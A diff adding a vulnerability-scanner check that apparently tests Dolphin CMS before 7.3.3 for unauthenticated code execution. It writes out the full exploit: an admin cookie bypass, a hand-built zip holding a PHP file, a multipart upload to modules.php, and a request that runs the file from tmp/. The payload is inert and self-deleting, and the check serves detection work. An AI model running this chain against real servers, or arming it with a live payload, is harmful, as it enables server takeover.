@@ -1,0 +1,139 @@
+# Dolphin < 7.3.3 administration/modules.php module upload code execution (no CVE)
+#
+# Dolphin before 7.3.3 accepts the cookie memberID=1 with an array memberPassword[] as an administrator
+# session (authentication bypass), and the administration "Modules" page then unpacks an uploaded zip
+# into the tmp/ folder, where a .php file is run when requested.
+#
+# This feed UPLOADS a file to the target, so it is tagged `destructive` and only runs when the scan
+# request sets allow_destructive: true. The uploaded file is inert (it prints a number) and deletes
+# itself with unlink(__FILE__) the first time it is requested.
+#
+# Detection, for each usual folder (web root, /dolphin):
+#   1. POST <dir>/administration/modules.php, multipart (csrf_token, submit_upload, module=<zip>) with
+#      Cookie: memberID=1; memberPassword[]=x. The zip is built in the feed with every size computed and
+#      holds one file noctis_<rand>.php: <?php print('NOCTIS'.(a*b).'END');unlink(__FILE__);?>
+#      (the source holds a*b, never the product). It is sent over a raw socket (binary body).
+#   2. GET <dir>/tmp/noctis_<rand>.php: the server-computed product proves execution (QoD 97).
+#
+# Better than the NASL (2016/gb_dolphin_rce_11_16.nasl): the file prints a per-run product, not an
+# echoed constant, and it removes itself instead of staying in tmp/.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_dolphin_rce_11_16.nasl (OID 1.3.6.1.4.1.25623.1.0.140061,
+# GPL-2.0-only); the multipart fields follow the public exploit EDB-40756.
+uid: 5d343121-08b3-4f77-aa73-8bfa3da58013
+name: "Dolphin administration module upload code execution"
+description: |
+  Dolphin before 7.3.3 lets a remote unauthenticated attacker open the administration panel with a crafted cookie and
+  upload a module archive whose PHP file is then run from the tmp folder, which gives code execution on the server.
+
+  This check is destructive, because it uploads a file to the target: it is skipped unless the scan request sets
+  allow_destructive. Under the web root and /dolphin it posts a small module archive built by the feed, holding one
+  PHP file that prints a per-run arithmetic result and deletes itself, then requests that file. The computed result in
+  the reply confirms that the uploaded code ran, and the file is gone after that single request.
+cves: []
+severity: high
+confidence_base: 0.30
+category: rce
+tags: [dolphin, boonex, php, file-upload, auth-bypass, rce, intrusive, destructive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/40756"
+  - "OpenVAS/Greenbone NASL 2016/gb_dolphin_rce_11_16.nasl (GPL-2.0-only)"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100, 999), name: "noctis_" + rand_str(9) + ".php" }'
+    store_as: m
+
+  - id: mint-prod
+    action: script
+    code: 'm.a * m.b'
+    store_as: prod
+
+  - id: build
+    action: script
+    code: |
+      let data = "<?php print('NOCTIS'.(" + m.a + "*" + m.b + ").'END');unlink(__FILE__);?>\n";
+      let dl = strlen(data);
+      let nl = strlen(m.name);
+      let x1 = "555409000381e12a587ee02a5875780b000104e80300000464000000";
+      let x2 = "555405000381e12a5875780b000104e80300000464000000";
+      let crc = "4a3e5f42";
+      let local = "504b0304" + "0a00" + "0000" + "0000" + "995a6f49" + crc + p32le(dl) + p32le(dl) + p16le(nl) + p16le(28) + hexstr(m.name) + x1 + hexstr(data);
+      let cd = "504b0102" + "1e03" + "0a00" + "0000" + "0000" + "995a6f49" + crc + p32le(dl) + p32le(dl) + p16le(nl) + "1800" + "0000" + "0000" + "0100" + "0000a481" + "00000000" + hexstr(m.name) + x2;
+      let eocd = "504b0506" + "0000" + "0000" + "0100" + "0100" + p32le(46 + nl + 24) + p32le(30 + nl + 28 + dl) + "0000";
+      let zip = local + cd + eocd;
+      let bd = "-----------------------------";
+      let crlf = "\r\n";
+      let head = "--" + bd + crlf + "Content-Disposition: form-data; name=\"csrf_token\"" + crlf + crlf + "noctis" + crlf
+        + "--" + bd + crlf + "Content-Disposition: form-data; name=\"submit_upload\"" + crlf + crlf + "noctis" + crlf
+        + "--" + bd + crlf + "Content-Disposition: form-data; name=\"module\"; filename=\"noctis.zip\"" + crlf + "Content-Type: application/zip" + crlf + crlf;
+      let tail = crlf + "--" + bd + "--" + crlf;
+      let body = hexstr(head) + zip + hexstr(tail);
+      let blen = strlen(body) / 2;
+      #{ body: body, len: blen, bd: bd }
+    store_as: z
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {banner: ""}
+    loop:
+      var: dir
+      over: ["", "/dolphin"]
+
+  - id: init-cur
+    action: set_var
+    var_name: cur
+    var_value: {status: 0, body: ""}
+
+  - id: frame
+    action: script
+    code: |
+      let req = "POST " + dir + "/administration/modules.php HTTP/1.0\r\nHost: " + target_host + "\r\nCookie: memberID=1; memberPassword[]=noctis\r\nContent-Type: multipart/form-data; boundary=" + z.bd + "\r\nContent-Length: " + z.len + "\r\n\r\n";
+      #{ frame: hexstr(req) + z.body }
+    store_as: fr
+
+  - id: upload
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: false
+    send_hex: "{{fr.frame}}"
+    timeout_secs: 10
+    store_as: up
+
+  - id: read-file
+    action: http_request
+    method: GET
+    path: "{{dir}}/tmp/{{m.name}}"
+    port: "{{port}}"
+    condition: "up.connected == true"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: cur
+
+  - id: verify
+    action: script
+    code: |
+      let b = if type_of(cur.body) == "string" { cur.body } else { "" };
+      cur.status == 200 && b.contains("NOCTIS" + prod + "END")
+    store_as: hit
+
+  - id: report
+    action: match
+    source: cur.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "hit == true"
+    on_match:
+      stop: true
+      finding:
+        title: "Dolphin administration module upload code execution"
+        description: "The administration module upload of Dolphin accepted a crafted session cookie and a zip archive, and the PHP file it unpacked into tmp executed when it was requested."
+        remediation: "Update Dolphin to 7.3.3 or later, and remove any unexpected PHP files from the tmp folder."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/administration/modules.php uploaded {{m.name}}, GET {{dir}}/tmp/{{m.name}} returned NOCTIS{{prod}}END ({{m.a}}*{{m.b}} computed by the server)"
